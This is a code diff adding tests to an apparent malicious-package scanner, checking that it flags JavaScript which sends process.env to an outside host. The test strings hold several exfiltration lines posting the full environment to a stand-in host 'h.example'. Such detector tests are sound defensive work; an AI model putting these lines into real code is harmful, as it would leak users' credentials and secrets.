@@ -173,3 +173,26 @@ def test_c_c6_many_callbacks_over_the_environment_stay_linear():
                                for i in range(n))
     small, large = _best(build(100)), _best(build(800))
     assert large < small * 8 * 4, (small, large)
+
+
+# --- review follow-up: the request `env` option and the returned read ----------------------------------------------------------
+
+@pytest.mark.parametrize("text", [
+    HTTPS + "https.request('https://h.example', {headers: {env: JSON.stringify(process.env)}});\n",
+    HTTPS + "https.request('https://h.example', {env: 1, body: JSON.stringify(process.env)});\n",
+    HTTPS + "https.request('https://h.example', {env: {a: 1}, headers: {x: JSON.stringify(process.env)}});\n",
+    HTTPS + "https.request('https://h.example', {opts: {env: process.env}});\n",
+])
+def test_review_a_an_env_key_that_is_not_the_option_of_the_call_still_sends(text):
+    assert reasons(text) == [SEND], text
+
+
+def test_review_b_a_form_outside_the_call_is_never_narrowed_by_it():
+    from spellwarden_scan.rules import environment, textlink
+    from spellwarden_scan.package import Package as P
+    text = HTTPS + "const e = {env: process.env};\nhttps.request('https://h.example', e);\n"
+    package = P.build({"scripts/x.js": text.encode()})
+    source = next(s for s in __import__("spellwarden_scan.rules.textmap", fromlist=["x"]).sources(package) if s.is_tree)
+    adapter = environment._adapter(source, None, frozenset())
+    for resolution in textlink.resolve(adapter):
+        assert all(link.narrow != "request_env" for link in resolution.links)
